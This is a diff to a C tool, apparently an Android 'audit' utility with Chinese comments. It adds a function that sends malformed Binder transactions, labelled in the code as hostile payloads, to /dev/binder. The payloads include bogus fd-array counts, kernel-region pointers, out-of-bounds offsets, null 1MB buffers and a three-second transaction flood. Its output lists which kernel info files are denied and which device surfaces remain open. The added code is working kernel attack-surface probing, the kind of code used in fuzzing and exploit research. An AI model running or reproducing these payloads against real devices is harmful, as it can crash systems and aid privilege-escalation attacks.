@@ -359,6 +359,156 @@ static void task_kgsl_call(void);
 static void task_leak_surface(int sec);
 static void task_dev_probe(int sec);
 static void task_sys_write(int sec);
+struct kbwr {
+    uint64_t write_size;
+    uint64_t write_consumed;
+    uint64_t write_buffer;
+    uint64_t read_size;
+    uint64_t read_consumed;
+    uint64_t read_buffer;
+};
+
+static long bt_send(int fd, unsigned int code, unsigned int flags, void *dptr, uint64_t dsize, void *optr, uint64_t osize, unsigned int *reply, unsigned long long *rgot) {
+    unsigned char wb[4 + 64];
+    unsigned char rb[256];
+    struct kbwr b;
+    memset(wb, 0, sizeof(wb));
+    memset(rb, 0, sizeof(rb));
+    *(unsigned int *)wb = 0x40406300U;
+    unsigned char *t = wb + 4;
+    *(unsigned int *)(t + 0) = 0;
+    *(unsigned long *)(t + 8) = 0;
+    *(unsigned int *)(t + 16) = code;
+    *(unsigned int *)(t + 20) = flags;
+    *(unsigned int *)(t + 24) = 0;
+    *(unsigned int *)(t + 28) = 0;
+    memcpy(t + 32, &dsize, 8);
+    memcpy(t + 40, &osize, 8);
+    uint64_t dp = (uint64_t)(uintptr_t)dptr;
+    uint64_t op = (uint64_t)(uintptr_t)optr;
+    memcpy(t + 48, &dp, 8);
+    memcpy(t + 56, &op, 8);
+    b.write_size = sizeof(wb);
+    b.write_consumed = 0;
+    b.write_buffer = (uint64_t)(uintptr_t)wb;
+    b.read_size = sizeof(rb);
+    b.read_consumed = 0;
+    b.read_buffer = (uint64_t)(uintptr_t)rb;
+    errno = 0;
+    long r = ioctl(fd, 0xc0306201UL, &b);
+    int e = errno;
+    if (reply) *reply = b.read_consumed >= 8 ? *(unsigned int *)(rb + 4) : 0;
+    if (rgot) *rgot = (unsigned long long)b.read_consumed;
+    errno = e;
+    return r;
+}
+
+static void task_binder_tx(void) {
+    int fd = open("/dev/binder", O_RDWR);
+    if (fd < 0) {
+        rep("  /dev/binder 打开失败 errno=%d\n", errno);
+        return;
+    }
+    int proto = 8;
+    ioctl(fd, 0xc0046209UL, &proto);
+    unsigned char d[256];
+    unsigned char o[16];
+    unsigned int reply = 0;
+    unsigned long long got = 0;
+    long r;
+    int e;
+
+    memset(d, 0, sizeof(d));
+    memset(o, 0, sizeof(o));
+    errno = 0;
+    r = bt_send(fd, 0, 0, d, 0, o, 0, &reply, &got);
+    e = errno;
+    rep("    空事务 handle=0 code=0        ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    memset(o, 0, 8);
+    *(unsigned int *)o = 0;
+    *(unsigned int *)(o + 4) = 24;
+    memset(d, 0, 24);
+    errno = 0;
+    r = bt_send(fd, 0x7fffffffU, 0x7f, d, 24, o, 8, &reply, &got);
+    e = errno;
+    rep("    大code 0x7fffffff 平对象    ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    memset(d, 0, 24);
+    *(unsigned int *)d = 6;
+    *(unsigned int *)(d + 4) = 0x7f;
+    *(unsigned long *)(d + 8) = 0x7fffffffUL;
+    *(unsigned long *)(d + 16) = 0;
+    errno = 0;
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    e = errno;
+    rep("    FDA 伪 fd 数 0x7fffffff     ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    memset(d, 0, 24);
+    *(unsigned int *)d = 7;
+    *(unsigned int *)(d + 4) = 0x7f;
+    *(unsigned long *)(d + 8) = 0xdeadbeef000UL;
+    errno = 0;
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    e = errno;
+    rep("    POINTER 内核区指针          ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    memset(o, 0, 8);
+    *(unsigned int *)o = 0xffffffffU;
+    *(unsigned int *)(o + 4) = 0xffffffffU;
+    errno = 0;
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    e = errno;
+    rep("    offset 0xffffffff            ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    errno = 0;
+    r = bt_send(fd, 1, 0x7f, d, 0, o, 8, &reply, &got);
+    e = errno;
+    rep("    零长载荷但带偏移            ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    errno = 0;
+    r = bt_send(fd, 1, 0x7f, NULL, 1048576ULL, NULL, 0, &reply, &got);
+    e = errno;
+    rep("    1MB 载荷空指针              ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    memset(d, 0, 24);
+    *(unsigned int *)d = 6;
+    *(unsigned int *)(d + 4) = 0x7f;
+    *(unsigned long *)(d + 8) = 0x10UL;
+    errno = 0;
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    e = errno;
+    rep("    FDA 偏移 0x10 越界读        ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+
+    struct timespec t0;
+    struct timespec t1;
+    clock_gettime(CLOCK_MONOTONIC, &t0);
+    unsigned long long sent = 0;
+    unsigned long long bad = 0;
+    int last = -1;
+    int chg = 0;
+    memset(d, 0, 24);
+    *(unsigned int *)d = 6;
+    *(unsigned int *)(d + 4) = 0x7f;
+    *(unsigned long *)(d + 8) = 0x7fffffffUL;
+    while (!g_stop) {
+        errno = 0;
+        r = bt_send(fd, 1, 0x7f, d, 24, o, 8, NULL, NULL);
+        sent++;
+        if (r < 0) {
+            bad++;
+            if (last != errno) {
+                chg++;
+                last = errno;
+            }
+        }
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        if (t1.tv_sec - t0.tv_sec >= 3) break;
+    }
+    rep("    事务风暴 3 秒 sent=%llu bad=%llu errno变点=%d last=%d\n", sent, bad, chg, last);
+    close(fd);
+}
+
 static int audit_body(int argc, char **argv);
 int cmd_audit(int argc, char **argv) {
     return out_run_isolated(audit_body, argc, argv, "诊断");
@@ -386,6 +536,8 @@ static int audit_body(int argc, char **argv) {
     out_printf("--- 方向 9/10 · 设备节点读写面全扫 ---\n");
     task_dev_probe(1);
     task_sys_write(1);
+    out_printf("--- 方向 11/11 · binder 事务面真发（BC_TRANSACTION 敌对载荷）---\n");
+    task_binder_tx();
     out_printf("--- 方向 10 · 已确认的 /proc · /sys 拒绝面 ---\n");
     out_printf("  kallsyms/config.gz/modules/slabinfo/kmsg/version/cmdline 全部 Permission denied（v0.3 起反复确认，不再重测）\n");
     out_printf("可用面清单：unix socket 全功能 · binder 读写 · kgsl 节点可开 · ashmem 节点可开 · /proc/net/unix 可读\n");
